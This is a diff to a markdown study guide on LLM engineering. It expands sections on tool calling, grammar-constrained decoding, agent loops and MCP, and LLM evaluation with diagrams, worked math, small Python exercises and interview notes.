@@ -983,7 +983,7 @@ Interpretability research has found real examples: "previous token" heads and "i
 {"type":"matrix","title":"Two heads, two jobs (sequence A B C A B)","items":[
  {"label":"previous-token head","rows":["A","B","C","A","B"],"cols":["A","B","C","A","B"],"scale":"heat","digits":1,"values":[[1,null,null,null,null],[0.9,0.1,null,null,null],[0.05,0.9,0.05,null,null],[0,0.05,0.9,0.05,null],[0,0,0.05,0.9,0.05]],"hl":[[4,3]]},
  {"label":"induction head","rows":["A","B","C","A","B"],"cols":["A","B","C","A","B"],"scale":"heat","digits":1,"values":[[1,null,null,null,null],[0.9,0.1,null,null,null],[0.9,0.05,0.05,null,null],[0.05,0.9,0.05,0,null],[0.05,0,0.9,0,0.05]],"hl":[[3,1]]}],
- "caption":"Left: each token looks one step back. Right: the second A looks at what followed the first A (B), so the model can predict B next."}
+ "caption":"Illustrative weights. Left: each token looks one step back. Right: the second A looks at what followed the first A (B), so the model can predict B next."}
 ```
 
 ## The shapes, carefully
@@ -5022,12 +5022,12 @@ The serving layer detects these tokens, parses the JSON, and presents it to you 
 Tool descriptions consume input tokens on every call. Fifty verbose tools can cost thousands of tokens per request and confuse tool selection.
 
 ```diagram
-{"type":"stack","title":"What the model actually sees (one token stream)","layers":[
- {"label":"<system> rules + tool schemas (JSON)","sub":"cacheable prefix","tag":"first"},
- {"label":"<user> Should I carry an umbrella in Pune?"},
- {"label":"<assistant> <tool_call>{\"name\":\"get_weather\",...}</tool_call>","sub":"model output","hl":true},
- {"label":"<tool> {\"temp_c\":31,\"condition\":\"sunny\"}","sub":"your result"},
- {"label":"<assistant> No umbrella needed today.","sub":"model output","tag":"last"}],
+{"type":"stack","title":"What the model sees: one token stream","layers":[
+ {"label":"system: rules + tool schemas","sub":"cached prefix","tag":"first"},
+ {"label":"user: umbrella in Pune?"},
+ {"label":"assistant: <tool_call>{…}","sub":"model","hl":true},
+ {"label":"tool: {temp_c: 31, sunny}","sub":"your code"},
+ {"label":"assistant: no umbrella","sub":"model","tag":"last"}],
  "side":[{"label":"Prompt","from":0,"to":1},{"label":"Loop","from":2,"to":4}],
  "caption":"Tools, calls and results are all just tokens in the chat template; special tokens let the server parse the call out."}
 ```
@@ -5049,16 +5049,19 @@ Worked example. Schema expects `{"sentiment": "positive" | "negative"}`. After g
 > i.e. set \( z_v = -\infty \) for illegal tokens, then softmax. Legal tokens keep their **relative** odds. Above, if "positive" has logit 1.2, "negative" 0.3 and "neutral" 2.0, the mask removes "neutral" and "positive" gets \( e^{1.2}/(e^{1.2}+e^{0.3}) \approx 0.71 \).
 
 ```diagram
-{"type":"array","title":"Grammar mask, token by token","rows":[{"label":"vocab","cells":["{\"sentiment\": \"","positive","negative","neutral","\"}","Sure!"],"indices":false}],
+{"type":"array","title":"Grammar mask, token by token","rows":[{"label":"vocab","cells":["OPEN","positive","negative","neutral","CLOSE","Sure!"],"indices":false}],
  "steps":[
-  {"rows":[{"label":"vocab","cells":["{\"sentiment\": \"","positive","negative","neutral","\"}","Sure!"],"indices":false,"ok":[0],"dim":[1,2,3,4,5],"marks":{"5":"wanted"}}],"note":"State 0: the model's favourite is 'Sure!', but only the opening of the object is legal."},
-  {"rows":[{"label":"vocab","cells":["{\"sentiment\": \"","positive","negative","neutral","\"}","Sure!"],"indices":false,"ok":[1,2],"bad":[3],"dim":[0,4,5],"marks":{"3":"wanted"}}],"note":"State 1: 'neutral' is the top logit but not in the enum, so it is masked; sample between positive (0.71) and negative (0.29)."},
-  {"rows":[{"label":"vocab","cells":["{\"sentiment\": \"","positive","negative","neutral","\"}","Sure!"],"indices":false,"ok":[4],"dim":[0,1,2,3,5]}],"note":"State 2: only the closing quote and brace are legal. The output is valid JSON by construction."}]}
+  {"rows":[{"label":"vocab","cells":["OPEN","positive","negative","neutral","CLOSE","Sure!"],"indices":false,"ok":[0],"dim":[1,2,3,4,5],"marks":{"5":"wanted"}}],"note":"State 0: the model's favourite is 'Sure!', but only OPEN = {\"sentiment\": \" is legal."},
+  {"rows":[{"label":"vocab","cells":["OPEN","positive","negative","neutral","CLOSE","Sure!"],"indices":false,"ok":[1,2],"bad":[3],"dim":[0,4,5],"marks":{"3":"wanted"}}],"note":"State 1: 'neutral' is the top logit but not in the enum, so it is masked; sample between positive (0.71) and negative (0.29)."},
+  {"rows":[{"label":"vocab","cells":["OPEN","positive","negative","neutral","CLOSE","Sure!"],"indices":false,"ok":[4],"dim":[0,1,2,3,5]}],"note":"State 2: only CLOSE = \"} is legal. The output is valid JSON by construction."}]}
 ```
 
 Implementation: compile the JSON Schema (or a regex or a context-free grammar) into a finite-state machine or pushdown automaton, precompute which vocabulary tokens are allowed from each state. Libraries: Outlines, XGrammar, llama.cpp GBNF grammars, and providers' strict structured-output modes.
 
 Caveat: constraints guarantee structure, not truth. Forcing a format the model finds unnatural can also lower answer quality; letting it reason in free text first and then produce the structured output can help.
+
+> [!PITFALL] The format tax
+> "Let Me Speak Freely?" (Tam et al., 2024) found strict JSON-mode output can hurt reasoning accuracy compared with free-form answers. Fixes: put a `reasoning` string field **before** the answer field (keys are generated in schema order), or reason in free text and then make a second, constrained extraction call.
 
 ## Code: a tool loop
 
@@ -5124,13 +5127,61 @@ Arguments are untrusted model output, possibly influenced by injected text in do
 
 ## Pitfalls
 
-- No iteration cap: the model can loop calling tools forever.
-- Dumping huge tool results (entire web pages) into context: slow, costly, and dilutes attention. Summarise or truncate.
-- Assuming the model will always call the tool when it should. Test tool selection in your evals.
+> [!PITFALL] No iteration cap
+> No iteration cap: the model can loop calling tools forever.
 
-## Interview angle
+> [!PITFALL] Giant tool results
+> Dumping huge tool results (entire web pages) into context: slow, costly, and dilutes attention. Summarise or truncate.
 
-"How does function calling work under the hood?" Schemas injected via the chat template, model fine-tuned to emit delimited JSON, server parses, app executes, result appended. "How do structured outputs guarantee JSON?" Grammar-constrained decoding by logit masking. "What are the security risks?" Untrusted arguments, injection, excessive privileges.
+> [!PITFALL] Untested tool selection
+> Assuming the model will always call the tool when it should. Test tool selection in your evals.
+
+> [!DEEP] How tool use is trained and how grammar engines stay fast
+> **Where the skill comes from.** Toolformer (Schick et al., Meta, 2023) showed a model can teach itself tool use: insert candidate API calls into text, keep only those whose results lower the loss on the following tokens, and fine-tune on the survivors. Gorilla (Patil et al., 2023) fine-tuned on API documentation and introduced the idea of retrieving docs at call time. Modern models are trained on large synthetic tool-use corpora (ToolBench, APIGen/xLAM-style pipelines that generate, execute and verify calls) plus RL on multi-turn tool tasks. The Berkeley Function Calling Leaderboard (BFCL) measures single, parallel, multi-turn and "should not call" cases separately; the last is where weaker models fail.
+>
+> **Grammar engines.** Willard and Louf (2023, the Outlines paper) compile a regex or JSON Schema into a finite-state machine and precompute, for every FSM state, which of the ~100k vocabulary tokens are legal, so masking costs a lookup instead of a vocabulary scan. JSON with nesting needs a pushdown automaton (a stack); XGrammar (Dong et al., 2024) splits tokens into context-independent ones (precomputed) and a small context-dependent set checked at runtime, overlapping mask computation with the GPU forward pass so overhead is near zero.
+>
+> **Token boundaries.** Grammars are written over characters; vocabularies contain multi-character tokens like `":"` or ` "`. A naive mask can forbid the token the model would naturally use and force an awkward split, hurting quality. Engines handle this by allowing any token whose characters keep the FSM in a live state (and "token healing" in prompting libraries backs up one token at the prompt boundary).
+>
+> **Strict modes have rules.** Provider strict modes typically support a subset of JSON Schema (e.g. every property listed as required, `additionalProperties: false`), and the first request with a new schema pays a compilation cost before it is cached.
+>
+> **Scaling to many tools.** Accuracy drops as the tool list grows. Remedies: tool retrieval (embed tool descriptions, show only the top 10–20 relevant ones), hierarchical routing (pick a toolset, then a tool), and keeping tool definitions at the start of the prompt so prompt caching absorbs their cost.
+
+## Try it
+
+> [!TRY] A constrained decoder in 20 lines
+> ```python
+> import math, json
+> VOCAB = ['{"sentiment": "', 'positive', 'negative', 'neutral', '"}', 'Sure! ', '{"mood": "']
+> ALLOWED = {0: {0}, 1: {1, 2}, 2: {4}}       # FSM state -> legal token ids under the schema
+> NEXT = {0: 1, 1: 2, 2: 3}                   # state transitions; 3 = accept
+> def fake_logits(state):                     # what an unconstrained model "wants" at each state
+>     return {0: [1.0, 0, 0, 0, 0, 2.5, 1.5],
+>             1: [0, 1.2, 0.3, 2.0, 0, 0, 0],
+>             2: [0, 0, 0, 0, 3.0, 1.0, 0]}[state]
+> def softmax(z):
+>     m = max(z); e = [math.exp(x - m) for x in z]; s = sum(e)
+>     return [x / s for x in e]
+> state, out = 0, ""
+> while state != 3:
+>     z = fake_logits(state)
+>     free = max(range(len(z)), key=z.__getitem__)
+>     masked = [x if i in ALLOWED[state] else -math.inf for i, x in enumerate(z)]   # the whole trick
+>     p = softmax(masked)
+>     pick = max(range(len(p)), key=p.__getitem__)
+>     print(f"state {state}: model wants {VOCAB[free]!r:12} -> mask allows {VOCAB[pick]!r} (p={p[pick]:.2f})")
+>     out += VOCAB[pick]; state = NEXT[state]
+> print(out, "->", json.loads(out))
+> ```
+> Expected: the model wants `'Sure! '`, then `'neutral'`; the mask forces `'{"sentiment": "'`, then `'positive'` (p = 0.71), then `'"}'`, and `json.loads` succeeds. Then make "negative" the highest legal logit and confirm the output changes but stays valid.
+
+> [!INTERVIEW]
+> "How does function calling work under the hood?" Schemas injected via the chat template, model fine-tuned to emit delimited JSON, server parses, app executes, result appended. "How do structured outputs guarantee JSON?" Grammar-constrained decoding by logit masking. "What are the security risks?" Untrusted arguments, injection, excessive privileges.
+
+> [!REMEMBER]
+> - The model never executes anything: it emits a structured request; your code validates, executes, and returns the result.
+> - Constrained decoding sets illegal-token logits to \( -\infty \) from a compiled grammar: valid format guaranteed, correctness not.
+> - Treat arguments as untrusted input: allow-lists, least privilege, iteration caps, human approval for destructive actions.
 
 ### Check yourself
 - Does the LLM execute the function? :: No; it emits a structured request, and the application executes it and returns the result.
@@ -5145,13 +5196,20 @@ Arguments are untrusted model output, possibly influenced by injected text in do
 - Structure vs truth :: Constrained decoding guarantees valid format, not correct content.
 - Cost of many tools :: Every definition consumes input tokens on every request and can confuse selection.
 - Why return error messages from tools :: The model can read them and retry with corrected arguments.
+- Toolformer :: Meta 2023: the model self-labels useful API calls (kept if they lower loss on later tokens) and fine-tunes on them.
 
 # Agents
-<!-- mins: 18 | tags: agents, react, memory, planning, multi-agent, mcp, langgraph -->
+<!-- mins: 24 | tags: agents, react, memory, planning, multi-agent, mcp, langgraph -->
+
+> [!TLDR]
+> An agent is an **LLM in a loop**: think, call a tool, observe the result, repeat until done. Everything else (planning, memory, reflection, multi-agent, MCP) decorates that loop. Agents pay off only when the path is open-ended **and** steps are verifiable, because per-step errors **compound**: \( 0.95^{20} \approx 0.36 \). Prefer a code-defined workflow whenever the steps are known.
 
 ## The problem
 
 Some tasks cannot be scripted in advance: "find why this test fails and fix it", "research these five companies and compare their pricing". The number and order of steps depend on what you discover along the way. An agent is an LLM that runs in a loop, choosing actions (tool calls) based on observations, until the goal is met.
+
+> [!ANALOGY]
+> A workflow is a recipe: the steps are fixed and a junior cook can follow them. An agent is a chef handed a fridge of unknown contents and asked for dinner: they open things, taste, adjust, and decide the next step from what they find. You want the chef only when the recipe cannot be written in advance, because chefs are expensive and occasionally set things on fire.
 
 ## Workflows vs agents
 
@@ -5161,6 +5219,12 @@ Anthropic's "Building effective agents" (2024) draws a useful line:
 - Agents: the LLM dynamically directs its own process and tool use.
 
 Start with the simplest thing that works. Most production "agents" are workflows with an LLM-driven step or two.
+
+```diagram
+{"type":"compare","title":"Workflow vs agent","cols":[
+ {"title":"Workflow","points":["Code decides the control flow","LLM fills in individual steps","Predictable cost and latency","Unit-testable paths"],"verdict":"Default choice","hl":true},
+ {"title":"Agent","points":["LLM decides the next step","Number of steps unknown upfront","Cost and latency vary per task","Debug via trajectories"],"verdict":"Open-ended tasks"}]}
+```
 
 ## ReAct: the core loop
 
@@ -5178,6 +5242,13 @@ Final answer: Your order shipped with DHL and should arrive on 11 December.
 ```
 
 Modern implementations use native function calling instead of parsing "Action:" text, and reasoning models do the "Thought" part internally, but the loop is the same.
+
+```diagram
+{"type":"cycle","title":"The ReAct loop","center":"until final answer or budget hit","items":["Thought: what do I need next?",{"label":"Action: tool call","hl":true},"Observation: tool result","Update context"]}
+```
+
+> [!KEY]
+> The agent's "state" is just its **context window**. Each turn appends an action and an observation, so managing what goes into that window (truncating, summarising, offloading to files) is most of agent engineering.
 
 ## Minimal agent loop
 
@@ -5237,6 +5308,21 @@ MCP is an open protocol introduced by Anthropic in November 2024, now supported 
 
 MCP does not change how models call tools; it standardises discovery and invocation between the app and tool providers. Security still applies: a malicious or compromised MCP server can inject instructions through tool descriptions or results.
 
+```diagram
+{"type":"flow","title":"MCP: one host, many servers","gap":[180,90],"nodes":[
+ {"id":"llm","label":"LLM","sub":"sees tool schemas","col":0,"row":0},
+ {"id":"host","label":"Host app","sub":"IDE, chat app","kind":"actor","col":1,"row":0,"hl":true},
+ {"id":"c1","label":"MCP client 1","col":0.5,"row":1},
+ {"id":"c2","label":"MCP client 2","col":1.5,"row":1},
+ {"id":"s1","label":"GitHub server","sub":"stdio, local","kind":"external","col":0.5,"row":2},
+ {"id":"s2","label":"DB server","sub":"Streamable HTTP","kind":"external","col":1.5,"row":2}],
+ "edges":[{"from":"host","to":"llm","label":"tools/list → schemas","dir":"both"},{"from":"host","to":"c1"},{"from":"host","to":"c2"},
+ {"from":"c1","to":"s1","label":"JSON-RPC","dir":"both"},{"from":"c2","to":"s2","label":"JSON-RPC","dir":"both"}],
+ "caption":"The host runs one client per server; servers expose tools, resources and prompts; the model never talks to a server directly."}
+```
+
+A tool call through MCP: the client sends `initialize` (version and capability negotiation), then `tools/list`; the host passes those schemas to the model; when the model emits a call, the client sends `tools/call` with the name and arguments and relays the result back. In December 2025 Anthropic donated MCP to the Linux Foundation's Agentic AI Foundation, and the spec is versioned by date.
+
 ## Frameworks landscape
 
 - LangGraph: agents as explicit state graphs with nodes, edges, checkpoints and human-in-the-loop. Good for controlled, durable workflows.
@@ -5249,22 +5335,85 @@ This space changes monthly. Frameworks speed up prototypes but add abstraction y
 ## When NOT to use agents
 
 - The steps are known: write a workflow. It is cheaper, faster, testable.
-- Low error tolerance without verification. Errors compound: at 95% per-step reliability, 20 steps succeed only `0.95^20 = 36%` of the time.
+- Low error tolerance without verification. Errors compound: at 95% per-step reliability, 20 steps succeed only \( 0.95^{20} \approx 36\% \) of the time.
 - Tight latency budgets: each step adds a full LLM call.
 - High-stakes irreversible actions without human approval.
+
+> [!MATH] Compounding errors, and why verification changes everything
+> If each step independently succeeds with probability \( p \), an \( n \)-step run succeeds with \( p^n \). If a reliable check (tests, schema validation, a compiler) catches a failed step and allows \( r \) retries, each step succeeds with \( 1-(1-p)^{r+1} \), so
+> $$
+> P(\text{run succeeds}) = \left(1-(1-p)^{r+1}\right)^{n}
+> $$
+> With \( p=0.95, n=20 \): no checks gives \( 0.36 \); one verified retry gives \( (1-0.05^2)^{20} = 0.9975^{20} \approx 0.95 \). Verification, not a smarter model, is what turns a 36% agent into a 95% agent. The catch: the check must actually detect the error.
+
+```diagram
+{"type":"plot","title":"Run success vs number of steps","x":[1,40],"y":[0,1],"xlabel":"steps n","ylabel":"P(success)","series":[
+ {"label":"p = 0.95, no checks","fn":"0.95**x"},
+ {"label":"p = 0.99, no checks","fn":"0.99**x","style":"dashed"},
+ {"label":"p = 0.95, 1 verified retry","fn":"0.9975**x"}],
+ "marks":[{"at":[20,0.358],"label":"0.36"},{"at":[20,0.951],"label":"0.95"}],
+ "caption":"Long horizons punish unreliable steps exponentially; a verifier with one retry flattens the curve."}
+```
 
 Agents shine when the path is genuinely open-ended, steps are verifiable (tests, compilers, search results), and mistakes are cheap to retry, which is why coding agents work well.
 
 ## Pitfalls
 
-- No step limit or budget; runaway loops and costs.
-- Feeding raw HTML or huge logs into context.
-- Too many tools with overlapping descriptions.
-- Evaluating only final answers. Inspect trajectories (traces) to find where agents go wrong.
+> [!PITFALL] Runaway loops
+> No step limit or budget; runaway loops and costs.
 
-## Interview angle
+> [!PITFALL] Context bloat
+> Feeding raw HTML or huge logs into context.
 
-"Design an agent that does X." Clarify whether a workflow suffices, define tools, loop with limits, memory, verification, human approval points, evaluation via trajectories, cost controls. "What is MCP?" Protocol, roles, primitives, JSON-RPC. "Why do agents fail?" Compounding errors, context bloat, poor tools.
+> [!PITFALL] Tool sprawl
+> Too many tools with overlapping descriptions.
+
+> [!PITFALL] Final-answer-only evals
+> Evaluating only final answers. Inspect trajectories (traces) to find where agents go wrong.
+
+> [!DEEP] What agent builders learned the hard way
+> **The agent-computer interface matters as much as the model.** SWE-agent (Yang et al., 2024) got large gains on SWE-bench not from a new model but from tools designed for an LLM: a file viewer showing 100 lines with line numbers, a search that returns compact summaries, an editor that lints and rejects syntactically broken edits. Design tools the way you would design an API for a junior engineer who cannot see your screen.
+>
+> **Context engineering.** Long runs fill the window with stale observations, and quality degrades well before the hard limit. Practical techniques: compaction (summarise old turns into a running state), writing notes and to-do lists to files and re-reading them, clearing old tool outputs, and delegating sub-tasks to sub-agents whose large intermediate context is thrown away after they return a short report.
+>
+> **Multi-agent economics.** Anthropic's write-up of its research system (2025) reported a multi-agent setup (lead plus parallel sub-agents) beat a single agent on breadth-first research, used about 15× the tokens of a chat, and that token usage alone explained most of the performance variance on their browsing evaluation. Read that as "parallel sub-agents are a way to spend more tokens usefully", which only pays for high-value tasks.
+>
+> **Measuring reliability, not just capability.** τ-bench (Sierra, 2024) runs each customer-service task several times and reports pass^k, the probability all k trials succeed; pass^8 is far below pass^1 for every model, which is exactly the compounding problem. METR (2025) measures the length of tasks (in human time) an agent completes with 50% success and found this "time horizon" doubled roughly every 7 months from 2019 to 2025, with 80%-reliability horizons several times shorter.
+>
+> **Search over plans.** Tree of Thoughts (Yao et al., 2023) and LATS (Zhou et al., 2023) treat reasoning steps as nodes in a search tree with an LLM value function. They help on puzzles with cheap evaluation; for most production tasks, a single strong reasoning model plus verification is simpler and as good.
+>
+> **Memory systems.** MemGPT (Packer et al., 2023, now Letta) pages information between the context and external storage like an operating system's virtual memory, with the LLM issuing the read and write calls itself. Voyager (Wang et al., 2023) stored successful Minecraft programs as a reusable skill library, an early form of procedural memory.
+
+## Try it
+
+> [!TRY] Simulate compounding errors and the value of a verifier
+> ```python
+> import random
+> random.seed(0)
+> def run(p_step, n_steps, retries=0, verifier_recall=1.0):
+>     for _ in range(n_steps):
+>         for attempt in range(retries + 1):
+>             if random.random() < p_step:
+>                 break                                  # step succeeded
+>             if random.random() > verifier_recall:      # error slipped past the check: run is doomed
+>                 return False
+>         else:
+>             return False                               # out of retries
+>     return True
+> for p, r, v in [(0.95, 0, 1.0), (0.95, 1, 1.0), (0.95, 2, 1.0), (0.95, 1, 0.5), (0.99, 0, 1.0)]:
+>     sims = sum(run(p, 20, r, v) for _ in range(20000)) / 20000
+>     exact = (1 - (1 - p) ** (r + 1)) ** 20 if v == 1.0 else None
+>     print(f"p={p} retries={r} verifier={v:.1f}: simulated {sims:.3f}" + (f"  formula {exact:.3f}" if exact else ""))
+> ```
+> Expected: about 0.36 with no checks, 0.95 with one verified retry, 0.998 with two, but only about 0.59 when the verifier catches half the errors; a 0.99-per-step model with no checks reaches 0.82. Then rewrite `run_agent` above to stop when a cost budget (tokens) is exhausted.
+
+> [!INTERVIEW]
+> "Design an agent that does X." Clarify whether a workflow suffices, define tools, loop with limits, memory, verification, human approval points, evaluation via trajectories, cost controls. "What is MCP?" Protocol, roles, primitives, JSON-RPC. "Why do agents fail?" Compounding errors, context bloat, poor tools. Quote the \( p^n \) arithmetic; it shows you reason about reliability, not demos.
+
+> [!REMEMBER]
+> - Agent = LLM + tools + loop + stopping rule; the context window is its state.
+> - Errors compound as \( p^n \); verifiable steps with retries are what make long tasks work.
+> - MCP standardises tool discovery and invocation (host, client, server; JSON-RPC; tools, resources, prompts), not the model's tool-calling ability.
 
 ### Check yourself
 - Workflow vs agent? :: Workflow: code-defined control flow around LLM calls. Agent: the LLM decides its own next steps and tool use in a loop.
@@ -5281,14 +5430,31 @@ Agents shine when the path is genuinely open-ended, steps are verifiable (tests,
 - MCP transports :: stdio for local servers, Streamable HTTP for remote servers.
 - LangGraph :: Framework modelling agents as stateful graphs with checkpoints and human-in-the-loop.
 - Multi-agent cost :: Many more tokens (Anthropic reported about 15x chat) plus coordination complexity.
-- Compounding error example :: `0.95^20 = 0.36`.
+- Compounding error example :: \( 0.95^{20} \approx 0.36 \); one verified retry per step lifts it to \( 0.9975^{20} \approx 0.95 \).
+- pass^k (τ-bench) :: Probability that all k repeated trials of a task succeed; measures reliability, falls fast with k.
 
 # Evaluating LLMs
-<!-- mins: 16 | tags: evaluation, benchmarks, contamination, llm-as-judge, pass-at-k -->
+<!-- mins: 22 | tags: evaluation, benchmarks, contamination, llm-as-judge, pass-at-k -->
+
+> [!TLDR]
+> Public benchmarks tell you roughly how capable a model is; **your own eval set** tells you whether your product works. Know the estimators (**pass@k**, Bradley-Terry ratings), the threats (**contamination, prompt sensitivity, saturation, judge bias**), and the statistics (**standard errors, paired comparisons**). Layer checks: code assertions, then calibrated LLM judges, then humans.
 
 ## The problem
 
 "Is model A better than model B?" and "did my prompt change make things worse?" are the central questions of LLM work. Outputs are open-ended, many answers can be correct, and public scores can be misleading. Evaluation is where serious practitioners distinguish themselves.
+
+> [!ANALOGY]
+> Benchmarks are standardised exams: useful for comparing candidates, gameable with test prep, and silent about whether someone fits your team. Your eval set is the work trial: narrower, but it measures the job you are hiring for.
+
+```diagram
+{"type":"mindmap","width":520,"center":"LLM evaluation","branches":[
+ {"label":"Capability","items":["Knowledge: MMLU-Pro","Reasoning: GPQA, AIME","Code: SWE-bench","Frontier: HLE, ARC-AGI"]},
+ {"label":"Preference","items":["LMArena (Bradley-Terry)","MT-Bench judges"]},
+ {"label":"Scoring methods","items":["Exact match","Unit tests, pass@k","LLM judge","Humans"]},
+ {"label":"Your app","items":["Assertions","Rubric judges","CI regression","Online A/B"],"hl":true},
+ {"label":"Threats","items":["Contamination","Prompt sensitivity","Saturation","Judge bias"]}],
+ "caption":"Leaderboards cover the left side of the map; shipping decisions live in 'Your app'."}
+```
 
 ## Public benchmarks
 
@@ -5310,13 +5476,26 @@ Benchmarks get saturated quickly; the field keeps moving to harder ones. Know th
 
 ## pass@k
 
-For code: generate n samples per problem, count c that pass the tests. The unbiased estimate of the probability that at least one of k samples passes:
+For code: generate n samples per problem, count c that pass the tests. The unbiased estimate of the probability that at least one of k samples passes (Chen et al., 2021, the Codex paper):
 
-```text
-pass@k = 1 - C(n - c, k) / C(n, k)
+$$
+\text{pass@}k = 1 - \frac{\binom{n-c}{k}}{\binom{n}{k}}
+$$
+
+\( \binom{n-c}{k} \) counts the ways to choose \( k \) samples that **all fail**; dividing by \( \binom{n}{k} \), all ways to choose \( k \), gives the probability a random \( k \)-subset contains no pass. One minus that is pass@k. Average it over problems.
+
+Worked example: \( n = 10, c = 3, k = 1 \): \( 1 - \binom{7}{1}/\binom{10}{1} = 1 - 7/10 = 0.3 \). For \( k = 5 \): \( 1 - \binom{7}{5}/\binom{10}{5} = 1 - 21/252 = 0.917 \).
+
+```diagram
+{"type":"plot","title":"pass@k for n = 10 samples, c = 3 correct","x":[1,8],"y":[0,1],"xlabel":"k","ylabel":"pass@k","series":[
+ {"label":"unbiased estimator","points":[[1,0.3],[2,0.533],[3,0.708],[4,0.833],[5,0.917],[6,0.967],[7,0.992],[8,1]],"kind":"line"},
+ {"label":"naive 1 − (1 − c/n)^k","fn":"1-(0.7)**x","style":"dashed"}],
+ "marks":[{"at":[5,0.917],"label":"0.917"}],
+ "caption":"The naive formula samples with replacement and underestimates pass@k (0.83 vs 0.92 at k = 5)."}
 ```
 
-Worked example: n = 10, c = 3, k = 1: `1 - C(7,1)/C(10,1) = 1 - 7/10 = 0.3`. For k = 5: `1 - C(7,5)/C(10,5) = 1 - 21/252 = 0.917`.
+> [!PITFALL] Comparing pass@1 with pass@10
+> pass@k rises steeply with k, so a model reported at pass@10 is not comparable to one at pass@1. For reasoning models also check whether a score is single-sample, majority vote (cons@64) or best-of-n with a verifier.
 
 ```python
 from math import comb
@@ -5337,6 +5516,13 @@ print(pass_at_k(10, 3, 1), pass_at_k(10, 3, 5))   # 0.3 0.9166...
 - Goodhart's law: once a benchmark is a target, labs optimise for it.
 - Arena biases: style, length and formatting influence votes; style-controlled rankings exist for this reason.
 
+> [!MATH] How Arena turns votes into ratings
+> The Bradley-Terry model gives each model a strength \( \theta_i \) and assumes
+> $$
+> P(i \text{ beats } j) = \frac{1}{1+e^{-(\theta_i-\theta_j)}}
+> $$
+> Fitting \( \theta \) by maximum likelihood (logistic regression on all pairwise votes) yields the leaderboard; scores are shown on an Elo-like scale where a 400-point gap means 10:1 odds, so a 100-point gap is about a 64% win rate. Confidence intervals come from bootstrapping the votes. Style control adds features (length, markdown) as extra regression covariates so they cannot masquerade as strength.
+
 ## LLM-as-judge
 
 Use a strong model to grade outputs: score against a rubric (pointwise) or pick the better of two (pairwise). Cheap and scalable; agreement with humans can be comparable to inter-human agreement on some tasks (MT-Bench paper, Zheng et al., 2023).
@@ -5350,11 +5536,27 @@ Known biases and mitigations:
 
 Write specific rubrics ("1 if the answer cites a source that contains the claim, else 0") rather than "rate quality 1-10". Binary or low-cardinality scales are more reliable. Calibrate the judge against 50-100 human labels before trusting it.
 
+Calibrate with an agreement statistic that corrects for chance, such as Cohen's kappa:
+
+$$
+\kappa = \frac{p_o - p_e}{1 - p_e}
+$$
+
+\( p_o \) is the observed agreement rate and \( p_e \) the agreement expected if judge and human labelled independently at their own base rates. Worked example on 100 items below: \( p_o = 0.80 \), \( p_e = 0.72 \cdot 0.68 + 0.28 \cdot 0.32 = 0.579 \), so \( \kappa = 0.221 / 0.421 \approx 0.52 \): "moderate", despite 80% raw agreement.
+
+```diagram
+{"type":"matrix","title":"Judge vs human on 100 answers","rows":["judge: pass","judge: fail"],"cols":["human: pass","human: fail"],"scale":"heat","values":[[60,12],[8,20]],"hl":[[0,1]],
+ "caption":"80% raw agreement, but most answers pass anyway; the 12 false passes are what kappa (0.52) punishes."}
+```
+
 ## Human evaluation
 
 The gold standard for subjective quality, but slow, expensive and noisy. Use clear guidelines, multiple raters, and measure inter-rater agreement (e.g. Cohen's kappa). Domain experts are needed for specialised content.
 
 ## Building an eval set for your app
+
+> [!KEY]
+> An eval set is a **unit-test suite for behaviour**. It is never finished: every production failure you find becomes a new case, so the suite encodes everything your product has ever got wrong.
 
 1. Collect 50-200 real or realistic inputs, including hard cases, edge cases and previously failed examples. Production logs are the best source.
 2. For each, define what good looks like: a reference answer, required facts, or assertions.
@@ -5377,24 +5579,78 @@ cases = [{"input": "Refund policy for damaged items?",
                      "short": lambda o: len(o.split()) < 120}}]
 ```
 
-Statistics: with 100 cases, a 3-point difference is often noise. For a pass rate near 0.8, the standard error is `sqrt(0.8 * 0.2 / 100) = 0.04`. Use more cases or paired comparisons before declaring a winner.
+Statistics: with 100 cases, a 3-point difference is often noise. For a pass rate near 0.8, the standard error is \( \sqrt{0.8 \times 0.2 / 100} = 0.04 \). Use more cases or paired comparisons before declaring a winner.
+
+> [!MATH] Error bars for evals
+> A pass rate \( \hat p \) on \( n \) independent cases has standard error \( \text{SE} = \sqrt{\hat p(1-\hat p)/n} \) and an approximate 95% interval \( \hat p \pm 1.96\,\text{SE} \): at \( n = 100, \hat p = 0.8 \) that is \( \pm 7.8 \) points. Comparing two systems on the **same** cases, analyse the per-case differences \( d_i = b_i - a_i \):
+> $$
+> \text{SE}(\bar d) = \frac{s_d}{\sqrt{n}}, \qquad s_d^2 = \operatorname{Var}(a) + \operatorname{Var}(b) - 2\operatorname{Cov}(a,b)
+> $$
+> Because the two systems succeed and fail on mostly the same cases, the covariance is large and the paired SE is much smaller than the unpaired one. Miller (Anthropic, 2024, "Adding Error Bars to Evals") recommends exactly this, plus clustered standard errors when questions come in groups (e.g. several questions per passage).
 
 ## Pitfalls
 
-- Choosing a model by leaderboard rank instead of on your own eval set.
-- Judging by a handful of hand-picked examples ("vibe checks") only.
-- Letting the eval set leak into prompts or few-shot examples.
+> [!PITFALL] Leaderboard shopping
+> Choosing a model by leaderboard rank instead of on your own eval set.
 
-## Interview angle
+> [!PITFALL] Vibe checks
+> Judging by a handful of hand-picked examples ("vibe checks") only.
 
-"How would you evaluate an LLM feature?" Task-specific eval set from real data, layered checks (assertions, LLM-judge with calibrated rubric, humans), regression runs in CI, online metrics and user feedback. "Why distrust benchmark scores?" Contamination, prompt sensitivity, saturation, construct validity. "Biases of LLM judges?" Position, verbosity, self-preference.
+> [!PITFALL] Eval leakage
+> Letting the eval set leak into prompts or few-shot examples.
+
+> [!DEEP] What evaluation specialists know
+> **Harnesses decide scores.** The same model can differ by several points between EleutherAI's lm-evaluation-harness, HELM (Stanford, Liang et al., 2022) and a lab's internal harness because of prompt template, few-shot choice, answer extraction (regex vs log-likelihood of each option) and chat template. Log-likelihood multiple-choice scoring and generative scoring can even rank models differently. Always report the harness, and use one harness for any comparison. UK AISI's Inspect is a widely used open framework for agentic and safety evals.
+>
+> **Why the "unbiased" in pass@k.** The naive \( 1-(1-c/n)^k \) treats the \( k \) draws as independent with replacement; real best-of-k draws distinct samples, so it underestimates (0.83 vs 0.92 above). Chen et al. also noted that estimating pass@k directly from exactly \( k \) samples has high variance; draw \( n \gg k \) and use the combinatorial formula.
+>
+> **Detecting contamination.** Besides fresh-equivalent sets (GSM1k), there are likelihood tests: Min-K% Prob (Shi et al., 2023) flags text whose least-likely tokens are still unusually likely, a sign of memorisation; canary strings embedded in benchmark files (BIG-bench) let labs filter them from training data. Time-split benchmarks (LiveCodeBench uses problems published after a model's cutoff) sidestep the issue.
+>
